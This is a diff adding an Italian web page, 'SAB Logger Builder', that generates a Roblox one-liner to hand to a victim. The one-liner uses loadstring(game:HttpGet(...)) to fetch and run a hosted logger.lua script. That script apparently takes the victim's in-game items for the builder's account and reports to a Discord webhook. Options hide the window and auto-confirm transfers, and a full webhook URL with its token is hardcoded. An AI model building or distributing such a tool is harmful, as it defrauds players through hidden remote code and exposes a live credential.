@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SAB Logger Builder</title>
+<style>
+  :root{
+    --bg:#0e0e12; --panel:#16161c; --line:#26262f; --txt:#e8e8ee; --dim:#8b8b9a;
+    --acc:#4ade80; --acc2:#22c55e; --warn:#fbbf24;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--txt);
+    font:14px/1.5 ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;padding:24px 16px 80px}
+  .wrap{max-width:720px;margin:0 auto}
+  h1{font-size:22px;margin:0 0 4px;letter-spacing:-.02em}
+  h1 span{color:var(--acc)}
+  .sub{color:var(--dim);margin:0 0 22px;font-size:13px}
+  .card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:16px;margin-bottom:14px}
+  label{display:block;font-size:12px;color:var(--dim);margin:0 0 6px;text-transform:uppercase;letter-spacing:.04em}
+  input[type=text],input[type=url],textarea{width:100%;background:#0b0b0f;border:1px solid var(--line);
+    border-radius:8px;color:var(--txt);padding:10px;font:13px ui-monospace,SFMono-Regular,Menlo,monospace}
+  textarea{resize:vertical;min-height:70px}
+  input:focus,textarea:focus{outline:none;border-color:var(--acc)}
+  .row{display:flex;gap:10px;flex-wrap:wrap}
+  .row>*{flex:1 1 200px}
+  .switches{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+  .sw{display:flex;align-items:center;justify-content:space-between;gap:10px;
+    background:#0b0b0f;border:1px solid var(--line);border-radius:8px;padding:10px 12px;font-size:13px;cursor:pointer}
+  .sw input{appearance:none;width:38px;height:20px;background:#2a2a34;border-radius:99px;position:relative;cursor:pointer;flex:none}
+  .sw input:checked{background:var(--acc2)}
+  .sw input::after{content:"";position:absolute;top:2px;left:2px;width:16px;height:16px;
+    background:#fff;border-radius:99px;transition:.15s}
+  .sw input:checked::after{left:20px}
+  .out{background:#08080b;border:1px solid var(--line);border-radius:8px;padding:12px;
+    font:12px/1.6 ui-monospace,Menlo,monospace;word-break:break-all;color:#a7f3d0;min-height:64px}
+  button{cursor:pointer;border-radius:8px;border:1px solid var(--line);background:#20202a;color:var(--txt);
+    padding:9px 14px;font-size:13px;font-weight:600}
+  button:hover{background:#2a2a36}
+  button.primary{background:var(--acc2);border-color:var(--acc2);color:#06210f}
+  button.primary:hover{background:var(--acc)}
+  .mini{display:flex;gap:8px;flex-wrap:wrap;margin-top:10px}
+  .hint{font-size:12px;color:var(--dim);margin-top:8px}
+  .warn{color:var(--warn)}
+  pre.prev{background:#08080b;border:1px solid var(--line);border-radius:8px;padding:10px;
+    font-size:11px;color:#9ca3af;overflow:auto;max-height:160px;margin:10px 0 0}
+  details summary{cursor:pointer;color:var(--dim);font-size:12px;margin-top:10px}
+  .toast{position:fixed;left:50%;transform:translateX(-50%);bottom:20px;background:var(--acc2);color:#06210f;
+    padding:10px 18px;border-radius:99px;font-weight:700;font-size:13px;opacity:0;pointer-events:none;transition:.2s}
+  .toast.on{opacity:1}
+  @media(max-width:520px){.switches{grid-template-columns:1fr}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>SAB <span>Logger</span> Builder</h1>
+  <p class="sub">Configura, genera la one-liner, passala alla vittima. Tutto viaggia dentro il link: nessun intermediario.</p>
+
+  <div class="card">
+    <label>URL dello script hostato</label>
+    <input id="scriptUrl" type="url" spellcheck="false">
+    <p class="hint">Deve puntare al tuo <code>logger.lua</code> pubblicato. Se cambi host, aggiornalo qui.</p>
+  </div>
+
+  <div class="card">
+    <label>Il tuo username Roblox (destinatario)</label>
+    <input id="owner" type="text" placeholder="vertex296" spellcheck="false">
+    <p class="hint">Su questo account lo script fa da ricevitore, su tutti gli altri da logger.</p>
+  </div>
+
+  <div class="card">
+    <label>Webhook Discord</label>
+    <input id="webhook" type="url" spellcheck="false">
+    <div class="mini">
+      <button onclick="testHook()">Prova webhook</button>
+      <span id="hookState" class="hint"></span>
+    </div>
+  </div>
+
+  <div class="card">
+    <label>Cosa prendere</label>
+    <div class="switches">
+      <label class="sw">Basi <input id="catBase" type="checkbox" checked></label>
+      <label class="sw">Gears <input id="catGear" type="checkbox" checked></label>
+      <label class="sw">Brainrot <input id="catBrain" type="checkbox" checked></label>
+      <label class="sw">Nascondi finestra <input id="hideWin" type="checkbox" checked></label>
+      <label class="sw">Conferma auto <input id="autoConf" type="checkbox" checked></label>
+      <label class="sw">Dry-run <input id="dryRun" type="checkbox"></label>
+      <label class="sw">Dump inventario <input id="dump" type="checkbox"></label>
+      <label class="sw">Richiesta auto <input id="autoReq" type="checkbox"></label>
+    </div>
+    <p class="hint">Il dump manda sul webhook la lista degli item con i nomi esatti, senza prelevare nulla: usalo per riempire il campo sotto.</p>
+  </div>
+
+  <div class="card">
+    <label>Solo questi item (uno per riga, vuoto = usa le categorie)</label>
+    <textarea id="pick" spellcheck="false" placeholder="Speed Coil&#10;Ballerina Cappuccina"></textarea>
+    <div class="row" style="margin-top:10px">
+      <div>
+        <label>Massimo item (0 = illimitato)</label>
+        <input id="maxItems" type="text" value="0">
+      </div>
+      <div>
+        <label>Pannello sulla vittima</label>
+        <select id="panel" style="width:100%;background:#0b0b0f;border:1px solid var(--line);
+          border-radius:8px;color:var(--txt);padding:10px;font-size:13px">
+          <option value="min">Ridotto</option>
+          <option value="hidden">Nascosto</option>
+          <option value="full">Aperto</option>
+        </select>
+      </div>
+    </div>
+  </div>
+
+  <div class="card">
+    <button class="primary" onclick="generate()" style="width:100%">Genera one-liner</button>
+    <div class="out" id="out">—</div>
+    <div class="mini">
+      <button onclick="copyOut()">Copia</button>
+      <button onclick="savePreset()">Salva profilo</button>
+      <button onclick="loadPreset()">Carica profilo</button>
+      <button onclick="resetAll()">Reset</button>
+    </div>
+    <p id="warnBox" class="hint warn"></p>
+    <details>
+      <summary>Anteprima configurazione</summary>
+      <pre class="prev" id="preview">—</pre>
+    </details>
+  </div>
+
+  <p class="hint">Il webhook viaggia in chiaro dentro la one-liner: chi la riceve può leggerlo. Non è un problema, ma non usare un webhook che usi per altro di importante.</p>
+</div>
+<div class="toast" id="toast">Fatto</div>
+
+<script>
+const $ = id => document.getElementById(id);
+const FIELDS = ["scriptUrl","owner","webhook","catBase","catGear","catBrain","hideWin","autoConf","dryRun","dump","autoReq","pick","maxItems","panel"];
+const DEFAULTS = {
+  webhook: "https://discord.com/api/webhooks/1576937929430016162/UJdrwhNHdybs4jgwI_nLFE5hXNXa9Br0pEOiCNOI_G_19B5tylM2xDX_tDht46lwCVwl",
+  scriptUrl: location.origin + location.pathname.replace(/[^/]*$/, "") + "logger.lua",
+  maxItems: "0", panel: "min",
+  catBase: true, catGear: true, catBrain: true, hideWin: true, autoConf: true
+};
+
+function toast(m){ const t=$("toast"); t.textContent=m; t.classList.add("on"); setTimeout(()=>t.classList.remove("on"),1400); }
+function cfgText(){
+  const pick = $("pick").value.split(/[\n,]+/).map(s=>s.trim()).filter(Boolean).join("|");
+  return [
+    "owner=" + $("owner").value.trim(),
+    "webhook=" + $("webhook").value.trim(),
+    "base=" + ($("catBase").checked?1:0),
+    "gear=" + ($("catGear").checked?1:0),
+    "brainrot=" + ($("catBrain").checked?1:0),
+    "hide=" + ($("hideWin").checked?1:0),
+    "confirm=" + ($("autoConf").checked?1:0),
+    "dry=" + ($("dryRun").checked?1:0),
+    "dump=" + ($("dump").checked?1:0),
+    "autoreq=" + ($("autoReq").checked?1:0),
+    "max=" + (parseInt($("maxItems").value)||0),
+    "panel=" + $("panel").value,
+    "pick=" + pick
+  ].join("\n");
+}
+function b64(s){ return btoa(unescape(encodeURIComponent(s))); }
+
+function generate(){
+  const url = $("scriptUrl").value.trim();
+  const warns = [];
+  if(!$("owner").value.trim()) warns.push("Manca il tuo username.");
+  if(!$("webhook").value.trim()) warns.push("Manca il webhook: nessun report.");
+  if(!url) warns.push("Manca l'URL dello script.");
+  $("warnBox").textContent = warns.join(" ");
+  $("preview").textContent = cfgText();
+  if(!url) { $("out").textContent = "—"; return; }
+  const code = 'loadstring(game:HttpGet("' + url + '"))("' + b64(cfgText()) + '")';
+  $("out").textContent = code;
+  localStorage.setItem("sab_cfg", JSON.stringify(Object.fromEntries(FIELDS.map(f=>[f, $(f).type==="checkbox"?$(f).checked:$(f).value]))));
+}
+function copyOut(){
+  const t = $("out").textContent;
+  if(!t || t === "—") return toast("Genera prima");
+  navigator.clipboard.writeText(t).then(()=>toast("Copiato"), ()=>toast("Copia manuale"));
+}
+function testHook(){
+  const url = $("webhook").value.trim();
+  if(!url) return toast("Manca il webhook");
+  $("hookState").textContent = "invio…";
+  fetch(url, {method:"POST", headers:{"Content-Type":"application/json"},
+    body: JSON.stringify({content:"Test dal builder: webhook funzionante."})})
+    .then(r=>{ $("hookState").textContent = r.ok ? "OK" : "errore " + r.status; })
+    .catch(()=>{ $("hookState").textContent = "errore di rete"; });
+}
+function savePreset(){
+  localStorage.setItem("sab_preset", JSON.stringify(Object.fromEntries(FIELDS.map(f=>[f, $(f).type==="checkbox"?$(f).checked:$(f).value]))));
+  toast("Profilo salvato");
+}
+function loadPreset(){
+  const raw = localStorage.getItem("sab_preset") || localStorage.getItem("sab_cfg");
+  if(!raw) return toast("Nessun profilo");
+  const o = JSON.parse(raw);
+  FIELDS.forEach(f=>{ if(o[f]!==undefined){ if($(f).type==="checkbox") $(f).checked=!!o[f]; else $(f).value=o[f]; } });
+  toast("Profilo caricato");
+}
+function resetAll(){
+  FIELDS.forEach(f=>{
+    if($(f).type==="checkbox") $(f).checked = !!DEFAULTS[f];
+    else $(f).value = DEFAULTS[f] ?? "";
+  });
+  $("out").textContent = "—"; $("preview").textContent = "—"; $("warnBox").textContent = "";
+  toast("Reset");
+}
+(function init(){
+  const saved = localStorage.getItem("sab_cfg");
+  const o = saved ? JSON.parse(saved) : {};
+  FIELDS.forEach(f=>{
+    const v = o[f] !== undefined ? o[f] : DEFAULTS[f];
+    if($(f).type==="checkbox") $(f).checked = !!v;
+    else if(v !== undefined) $(f).value = v;
+  });
+})();
+</script>
+</body>
+</html>
